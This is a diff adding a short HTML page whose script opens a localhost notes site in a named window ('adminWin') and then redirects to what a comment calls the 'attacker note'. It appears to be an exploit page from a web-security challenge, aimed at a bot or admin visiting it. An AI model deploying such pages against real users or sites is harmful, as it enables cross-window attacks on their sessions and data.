@@ -1,0 +1,15 @@
+<!doctype html>
+<html>
+  <body>
+    <script>
+      // open notes page in a SAME-ORIGIN named window
+      window.open("http://localhost:3000/notes", "adminWin");
+
+      // wait for the named window to exist, then navigate this page to attacker note
+      // (give more time to be safe)
+      setTimeout(function(){
+        location = "http://localhost:3000/note/test/4";
+      }, 2000);
+    </script>
+  </body>
+</html>
